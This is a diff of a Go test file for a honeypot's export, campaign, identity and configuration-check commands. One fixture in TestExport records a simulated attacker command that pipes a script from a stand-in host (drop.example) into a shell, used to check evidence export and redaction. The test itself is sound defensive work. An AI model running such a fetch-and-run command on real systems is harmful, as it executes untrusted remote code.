@@ -5,22 +5,28 @@ import (
 	"bytes"
 	"context"
 	"errors"
+	"fmt"
 	"io"
 	"log/slog"
 	"maps"
 	"net"
 	"net/http"
+	"net/netip"
 	"os"
 	"path/filepath"
 	"regexp"
 	"slices"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
 
 	"github.com/the-it-dept/honeypot/deploy"
 	"github.com/the-it-dept/honeypot/internal/config"
+	"github.com/the-it-dept/honeypot/internal/event"
+	"github.com/the-it-dept/honeypot/internal/evidence"
 	"github.com/the-it-dept/honeypot/internal/identity"
+	"github.com/the-it-dept/honeypot/internal/store"
 	"github.com/the-it-dept/honeypot/internal/svc"
 )
 
@@ -129,7 +135,7 @@ listeners:
 	defer c.Close()
 	stop()
 
-	for _, f := range []string{identityFile, statsFile} {
+	for _, f := range []string{identityFile, statsFile, evidenceFile} {
 		if i, err := os.Stat(filepath.Join(dir, f)); err != nil || i.Mode().Perm() != 0o600 {
 			t.Errorf("%s: %v", f, err)
 		}
@@ -152,6 +158,13 @@ listeners:
 		t.Fatalf("flags after the argument: %v\n%s", err, out)
 	}
 
+	if out, err = call(t, "report", "-state", dir, "-since", "1h"); err != nil || !strings.Contains(out, "New: never seen here before") {
+		t.Fatalf("report: %v\n%s", err, out)
+	}
+	if out, err = call(t, "report", "-state", dir, "-service", "http"); err != nil || strings.Contains(out, "New: never") {
+		t.Fatalf("what is known of all services is in the report of one: %v\n%s", err, out)
+	}
+
 	_, stop = start(t, cfg, nil)
 	stop()
 	if after, _ := os.ReadFile(filepath.Join(dir, identityFile)); !bytes.Equal(before, after) || len(before) == 0 {
@@ -159,6 +172,69 @@ listeners:
 	}
 	if out, _ := call(t, "report", "-state", dir); !strings.Contains(out, "/.env") {
 		t.Fatal("the restart lost the log")
+	}
+}
+
+// TestExport has two callers from one network and one from another try the same key, of whom the evidence then knows.
+func TestExport(t *testing.T) {
+	dir := filepath.Join(t.TempDir(), "state")
+	conf := filepath.Join(t.TempDir(), "honeypot.yaml")
+	text := "state_dir: " + dir + "\nmodel: b300\nsensor: our-own-sensor\npublic_ip: 203.0.113.10\nlisteners:\n  - {service: ssh, addr: \"127.0.0.1:0\"}\n"
+	if err := os.WriteFile(conf, []byte(text), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := call(t, "export", "-config", conf); err == nil {
+		t.Error("exports what no honeypot has written")
+	}
+	cfg := parse(t, text)
+	_, stop := start(t, cfg, nil)
+	stop()
+	book := evidence.New()
+	log, err := store.OpenLog(store.Options{Dir: filepath.Join(dir, eventDir), MinFree: 1})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for i, a := range []string{"198.51.100.7", "9.9.9.9", "192.0.2.60"} {
+		for _, k := range []event.Kind{event.ConnOpen, event.Command, event.ConnClose} {
+			e := event.Event{Time: time.Now(), Kind: k, Session: fmt.Sprint("s", i), Service: "ssh", SrcIP: netip.MustParseAddr(a)}
+			if k == event.Command {
+				e.Command = "curl http://drop.example/x.sh | sh; curl http://drop.example/our-own-sensor"
+			}
+			book.Write(e)
+			log.Write(e)
+		}
+	}
+	if err := errors.Join(log.Close(), saveCasebook(dir, book)); err != nil {
+		t.Fatal(err)
+	}
+	for _, f := range evidence.Formats {
+		want := "drop.example"
+		if f[0] == "blocklist" {
+			want = "9.9.9.9\n"
+		}
+		out, err := call(t, "export", "-config", conf, "-format", f[0])
+		if err != nil || !strings.Contains(out, want) {
+			t.Errorf("%s: %v\n%s", f[0], err, out)
+		}
+		if out, err = call(t, "export", "-config", conf, "-format", f[0], "-public"); err != nil || !strings.Contains(out, want) || strings.Contains(out, "our-own-sensor") {
+			t.Errorf("%s, for anybody: %v\n%s", f[0], err, out)
+		}
+	}
+	if _, err := call(t, "export", "-config", conf, "-format", "xml"); err == nil {
+		t.Error("exports in a format that there is not")
+	}
+	if _, err := call(t, "export", "-config", conf+"x", "-state", dir, "-public"); err == nil {
+		t.Error("gives away what it has without knowing what must not be told")
+	}
+	id := book.Campaigns(time.Time{})[0].ID
+	if out, err := call(t, "campaigns", "-state", dir); err != nil || !strings.Contains(out, id) {
+		t.Errorf("campaigns: %v\n%s", err, out)
+	}
+	if out, err := call(t, "campaigns", "-state", dir, id); err != nil || !strings.Contains(out, "drop.example/x.sh") {
+		t.Errorf("campaign: %v\n%s", err, out)
+	}
+	if _, err := call(t, "campaigns", "-state", dir, "nosuch"); err == nil {
+		t.Error("shows a campaign that there is not")
 	}
 }
 
@@ -201,6 +277,38 @@ func TestAPublicDashboardNeedsAToken(t *testing.T) {
 	}
 }
 
+// The lists that names come from change between releases. The machine of an install does not: what it chose at the first
+// start is saved, and a start that would choose otherwise reads that.
+func TestAnUpgradeKeepsTheMachine(t *testing.T) {
+	dir := t.TempDir()
+	cfg := parse(t, "state_dir: "+dir+"\nlisteners: [{service: ssh, addr: '127.0.0.1:0'}]")
+	_, stop := start(t, cfg, nil)
+	stop()
+	id, err := loadIdentity(dir, "")
+	if err != nil || len(id.Chosen) < 50 {
+		t.Fatalf("%d choices are saved, %v", len(id.Chosen), err)
+	}
+	for _, label := range []string{"running/kernel", "pick/user/admin", "word/site", "model"} {
+		if id.Chosen[label] == "" {
+			t.Errorf("%s is not saved", label)
+		}
+	}
+	id.Chosen["running/kernel"], id.Chosen["pick/user/admin"] = "6.8.0-7-generic", "of-old" // what an earlier release knew
+	name := func() (string, string) {
+		names := cfg.Names()
+		names.Kept = id.kept(cfg)
+		m := identity.Named(identity.Seed(id.Seed), cfg.Model, cfg.PublicIP, id.First, names)
+		return m.Versions.Kernel, m.Pick("user/admin", "of-now")
+	}
+	if kernel, admin := name(); kernel != "6.8.0-7-generic" || admin != "of-old" {
+		t.Errorf("after the upgrade it has %s and %s", kernel, admin)
+	}
+	cfg.Site = "fra" // a machine that the operator asked for is another one
+	if _, admin := name(); admin != "of-now" {
+		t.Errorf("in another place the administrator is still %s", admin)
+	}
+}
+
 func TestADamagedIdentityIsNotReplaced(t *testing.T) {
 	dir := t.TempDir()
 	path := filepath.Join(dir, identityFile)
@@ -215,10 +323,28 @@ func TestADamagedIdentityIsNotReplaced(t *testing.T) {
 	}
 }
 
+// A disk that was full at the first start leaves an empty file, and that is no reason never to start again.
+func TestAnEmptyIdentityIsNone(t *testing.T) {
+	dir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(dir, identityFile), nil, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	a, err := loadIdentity(dir, "")
+	if err != nil || a.Seed == "" {
+		t.Fatal(a, err)
+	}
+	if b, err := loadIdentity(dir, ""); err != nil || b.Seed != a.Seed || !b.First.Equal(a.First) {
+		t.Errorf("%v became %v, %v", a, b, err)
+	}
+	if l, _ := os.ReadDir(dir); len(l) != 1 {
+		t.Errorf("left over: %v", l)
+	}
+}
+
 // profile is what init writes for one.
 func profile(t *testing.T, name string) *config.Config {
 	t.Helper()
-	text, err := deploy.Config(name)
+	text, err := deploy.Config(name, identity.Seed("profile").Int)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -257,17 +383,17 @@ func TestProfiles(t *testing.T) {
 	if used := services(cfg); cfg.Bait != "all" || len(used) != len(svc.Names()) {
 		t.Errorf("bait %q, and %d of %d services", cfg.Bait, len(used), len(svc.Names()))
 	}
-	def := profile(t, deploy.Default)
+	def := profile(t, deploy.Owner)
 	if n := len(def.Listeners); n < 12 || n > 15 || def.Bait != "seeded" {
-		t.Errorf("the default has %d listeners and bait %q", n, def.Bait)
+		t.Errorf("the machine has %d listeners and bait %q", n, def.Bait)
 	}
 	for _, never := range []string{"smb", "rdp", "s7comm", "modbus", "rtsp", "adb", "winbox", "sip", "gopher", "finger", "whois", "irc", "minecraft", "bgp", "telnet"} {
 		if services(def)[never] {
-			t.Errorf("the default is not one machine: it has %s", never)
+			t.Errorf("that is not one machine: it has %s", never)
 		}
 	}
 	if example := parse(t, deploy.Example); !slices.Equal(ports(example), ports(def)) {
-		t.Error("the example is not the default profile")
+		t.Error("the example is not its first group")
 	}
 	sum := 0
 	for _, g := range deploy.Groups() {
@@ -279,25 +405,62 @@ func TestProfiles(t *testing.T) {
 	if sum != len(cfg.Listeners) {
 		t.Errorf("the groups have %d listeners, and everything %d", sum, len(cfg.Listeners))
 	}
-	two := profile(t, deploy.Default+", windows")
+	two := profile(t, deploy.Owner+", windows")
 	if s := services(two); !s["rdp"] || !s["ollama"] || s["mysql"] {
 		t.Errorf("%v", s)
 	}
 	for _, bad := range []string{"", ",", "nonsense", "windows,nonsense"} {
-		if _, err := deploy.Config(bad); err == nil {
+		if _, err := deploy.Config(bad, nil); err == nil {
 			t.Errorf("%q is a profile", bad)
 		}
 	}
 }
 
-// What make run starts is the default profile, with nothing open to anybody else.
-func TestTheTrialIsTheDefaultProfile(t *testing.T) {
+// One scan for a set of ports must not find every install.
+func TestTheDefaultDiffers(t *testing.T) {
+	sets, one := map[string]int{}, map[string]int{}
+	const seeds = 60
+	for i := range seeds {
+		seed := identity.Seed(fmt.Sprint("default ", i))
+		text, err := deploy.Config(deploy.Default, seed.Int)
+		if err != nil {
+			t.Fatal(err)
+		}
+		cfg := parse(t, text)
+		cfg.StateDir = t.TempDir()
+		if _, err := check(cfg, false); err != nil {
+			t.Fatal(err)
+		}
+		on := services(cfg)
+		if n := len(cfg.Listeners); n < 5 || n > 9 || !on["ssh"] || !on["http"] {
+			t.Errorf("%d listeners: %v", n, on)
+		}
+		sets[strings.Join(ports(cfg), " ")]++
+		for _, p := range ports(cfg) {
+			one[p]++
+		}
+	}
+	if len(sets) < seeds*8/10 {
+		t.Errorf("%d sets of ports in %d installs", len(sets), seeds)
+	}
+	for p, n := range one {
+		if n > seeds*3/4 && p != "22" && p != "80" {
+			t.Errorf("%d of %d have port %s", n, seeds, p)
+		}
+	}
+	if len(one) < 17 {
+		t.Errorf("only %d ports in all", len(one))
+	}
+}
+
+// What make run starts is the first group, with nothing open to anybody else.
+func TestTheTrialIsTheFirstGroup(t *testing.T) {
 	b, err := os.ReadFile("../../deploy/try.yaml")
 	if err != nil {
 		t.Fatal(err)
 	}
 	cfg := parse(t, string(b))
-	if want := services(profile(t, deploy.Default)); !maps.Equal(services(cfg), want) {
+	if want := services(profile(t, deploy.Owner)); !maps.Equal(services(cfg), want) {
 		t.Errorf("%v, want %v", services(cfg), want)
 	}
 	for _, l := range cfg.Listeners {
@@ -322,7 +485,7 @@ func TestTheComposeFilePublishesTheExamplesPorts(t *testing.T) {
 		slices.Sort(out)
 		return out
 	}
-	def, all := profile(t, deploy.Default), profile(t, deploy.Everything)
+	def, all := profile(t, deploy.Owner), profile(t, deploy.Everything)
 	if got, want := published(""), ports(def); !slices.Equal(got, want) {
 		t.Errorf("compose publishes\n%v\nand the example listens on\n%v", got, want)
 	}
@@ -402,16 +565,29 @@ func TestCheckAndRunAgree(t *testing.T) {
 		"nothing":              {"", "no listeners", ""},
 		"no address":           {ssh, "", "public_ip is not set"},
 		"a private address":    {ssh + "public_ip: 10.0.0.1", "", "10.0.0.1 cannot be reached"},
-		"fine":                 {ssh + "public_ip: 203.0.113.10", "", ""},
-		"a wildcard of none":   {dns + "public_ip: 203.0.113.10\nacme: {enabled: true, email: a@example.com, wildcard: true}", "wildcard needs a domain", ""},
-		"a wildcard, no dns":   {ssh + "public_ip: 203.0.113.10\nzones: [example.com]\nacme: {enabled: true, email: a@example.com, wildcard: true}", "none listens on UDP", ""},
-		"certificates of none": {ssh + "public_ip: 203.0.113.10\nacme: {enabled: true, email: a@example.com}", "there are none", ""},
-		"a wildcard, off":      {ssh + "public_ip: 203.0.113.10\nacme: {wildcard: true}", "", "does nothing"},
-		"zones, no dns":        {ssh + "public_ip: 203.0.113.10\nzones: [example.com]", "", "somebody else must answer"},
+		"fine":                 {ssh + "public_ip: 9.9.9.9", "", ""},
+		"a wildcard of none":   {dns + "public_ip: 9.9.9.9\nacme: {enabled: true, email: a@example.com, wildcard: true}", "wildcard needs a domain", ""},
+		"a wildcard, no dns":   {ssh + "public_ip: 9.9.9.9\nzones: [example.com]\nacme: {enabled: true, email: a@example.com, wildcard: true}", "none listens on UDP", ""},
+		"certificates of none": {ssh + "public_ip: 9.9.9.9\nacme: {enabled: true, email: a@example.com}", "there are none", ""},
+		"a wildcard, off":      {ssh + "public_ip: 9.9.9.9\nacme: {wildcard: true}", "", "does nothing"},
+		"zones, no dns":        {ssh + "public_ip: 9.9.9.9\nzones: [example.com]", "", "somebody else must answer"},
 		"zones, no address":    {dns + "zones: [example.com]", "no address to answer with", ""},
-		"passive over ssh":     {"public_ip: 203.0.113.10\npassive_ports: 2000-3000\nlisteners: [{service: ssh, addr: '127.0.0.1:2222'}]", "2222, on which ssh", ""},
-		"ftp, no ports":        {"public_ip: 203.0.113.10\nlisteners: [{service: ftp, addr: ':0'}]", "", "refuses every listing"},
-		"one port twice":       {"public_ip: 203.0.113.10\nlisteners: [{service: ssh, addr: ':2222'}, {service: telnet, addr: ':2222'}]", "ssh and telnet are both on", ""},
+		"passive over ssh":     {"public_ip: 9.9.9.9\npassive_ports: 2000-3000\nlisteners: [{service: ssh, addr: '127.0.0.1:2222'}]", "2222, on which ssh", ""},
+		"ftp, no ports":        {"public_ip: 9.9.9.9\nlisteners: [{service: ftp, addr: ':0'}]", "", "refuses every listing"},
+		"an example's address": {ssh + "public_ip: 203.0.113.10", "", "203.0.113.10 cannot be reached"},
+		"an example's IPv6":    {ssh + "public_ip: 9.9.9.9\npublic_ipv6: 2001:db8::10", "", "2001:db8::10 cannot be reached"},
+		"dns on another port":  {"public_ip: 9.9.9.9\nzones: [example.com]\nlisteners: [{service: dns, addr: ':5353', proto: both}]", "", "ask port 53"},
+		"no port for a proof":  {ssh + "public_ip: 9.9.9.9\nzones: [example.com]\nacme: {enabled: true, email: a@example.com, per_host_daily: 2}", "", "port 80 or 443"},
+		"a seed to guess":      {ssh + "public_ip: 9.9.9.9\nseed: a", "", "can be guessed"},
+		"a typing mistake":     {"public_ip: 9.9.9.9\nlisteners: [{service: dns, addr: ':0', proto: both, options: {anyy: 'true'}}]", "anyy", ""},
+		"yes and no":           {"public_ip: 9.9.9.9\nlisteners: [{service: dns, addr: ':0', proto: both, options: {any: 'yes'}}]", "not one of true, false", ""},
+		"the dashboard's port": {"public_ip: 9.9.9.9\nadmin: {addr: '127.0.0.1:8099'}\nlisteners: [{service: http, addr: ':8099'}]", "the dashboard and http are both on", ""},
+		"an address and all":   {"public_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: '127.0.0.1:2222'}, {service: telnet, addr: '0.0.0.0:2222'}]", "ssh and telnet are both on", ""},
+		"two addresses":        {"public_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: '127.0.0.1:2222'}, {service: telnet, addr: '127.0.0.2:2222'}]", "", ""},
+		"no such port":         {"public_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: ':70000'}]", "not a port", ""},
+		"a name to listen on":  {"public_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: 'example.com:22'}]", "not the address of a network card", ""},
+		"no pages":             {ssh + "public_ip: 9.9.9.9\nfronts: /no/such/directory", "fronts", ""},
+		"one port twice":       {"public_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: ':2222'}, {service: telnet, addr: ':2222'}]", "ssh and telnet are both on", ""},
 	} {
 		cfg := parse(t, c.text)
 		cfg.StateDir = t.TempDir()
@@ -443,6 +619,88 @@ func TestCheckAndRunAgree(t *testing.T) {
 	}
 	if err := writable(filepath.Join(t.TempDir(), "new", "deep")); err != nil {
 		t.Error(err)
+	}
+}
+
+// A honeypot that runs has all of its ports, and check says so once and not for each of them.
+func TestCheckBesideARunningOne(t *testing.T) {
+	var held []string
+	for range 3 {
+		l, err := net.Listen("tcp", "127.0.0.1:0")
+		if err != nil {
+			t.Fatal(err)
+		}
+		defer l.Close()
+		held = append(held, l.Addr().String())
+	}
+	text := "state_dir: " + t.TempDir() + "\npublic_ip: 9.9.9.9\nlisteners: ["
+	for _, a := range held {
+		text += "{service: ssh, addr: '" + a + "'}, "
+	}
+	err := checked(parse(t, text+"]"))
+	if err == nil || !strings.Contains(err.Error(), "-bind=false") || strings.Contains(err.Error(), held[0]) {
+		t.Errorf("all are taken: %v", err)
+	}
+	err = checked(parse(t, text+"{service: ssh, addr: '127.0.0.1:0'}, {service: http, addr: '127.0.0.1:0'}]"))
+	if err == nil || strings.Contains(err.Error(), "-bind=false") || !strings.Contains(err.Error(), held[0]) || !strings.Contains(err.Error(), "ss -tulpn") {
+		t.Errorf("some are taken: %v", err)
+	}
+	_, port, _ := net.SplitHostPort(held[0])
+	n, _ := strconv.Atoi(port)
+	if l := busy(&passive{host: "127.0.0.1", first: n, last: n}); len(l) != 1 || !strings.Contains(l[0], port) {
+		t.Errorf("something on a passive port: %q", l)
+	}
+	if l := absent(netip.MustParseAddr("2001:4860::1")); len(l) != 1 {
+		t.Errorf("an address of somebody else: %q", l)
+	}
+	if l := append(absent(netip.MustParseAddr("::1")), absent(netip.Addr{})...); len(l) != 0 {
+		t.Errorf("our own address: %q", l)
+	}
+}
+
+// What is damaged in the state directory keeps the honeypot from starting, so check says it.
+func TestCheckReadsTheIdentity(t *testing.T) {
+	dir := t.TempDir()
+	cfg := parse(t, "state_dir: "+dir+"\npublic_ip: 9.9.9.9\nlisteners: [{service: ssh, addr: '127.0.0.1:0'}]")
+	if err := os.WriteFile(filepath.Join(dir, identityFile), []byte("{"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if err := checked(cfg); err == nil || !strings.Contains(err.Error(), "damaged") {
+		t.Error(err)
+	}
+	if l := foreign(dir); len(l) != 0 {
+		t.Errorf("not ours: %v", l)
+	}
+}
+
+// A service that is given an option it does not have says so, and check with it.
+func TestNoServiceTakesAnOptionItDoesNotHave(t *testing.T) {
+	for _, n := range svc.Names() {
+		l := config.Listener{Service: n, Addr: "127.0.0.1:0", Proto: "tcp", Options: map[string]string{"no_such_option": "1"}}
+		cfg := &config.Config{StateDir: t.TempDir(), Listeners: []config.Listener{l}}
+		if _, err := check(cfg, false); err == nil || !strings.Contains(err.Error(), "no_such_option") {
+			t.Errorf("%s: %v", n, err)
+		}
+	}
+	text, err := os.ReadFile("../../docs/services.md")
+	if err != nil {
+		t.Fatal(err)
+	}
+	for n, l := range optionsOf { // and takes those that the documentation has
+		for k, choices := range l {
+			if len(choices) == 0 {
+				continue
+			}
+			for _, v := range choices {
+				x := config.Listener{Service: n, Addr: "127.0.0.1:0", Proto: "tcp", Options: map[string]string{k: v}}
+				if _, err := check(&config.Config{StateDir: t.TempDir(), Listeners: []config.Listener{x}}, false); err != nil {
+					t.Errorf("%s with %s: %s: %v", n, k, v, err)
+				}
+			}
+			if !regexp.MustCompile("(?m)^.*`" + n + "`.*`" + k + "`").Match(text) {
+				t.Errorf("docs/services.md does not say that %s has %s", n, k)
+			}
+		}
 	}
 }
 
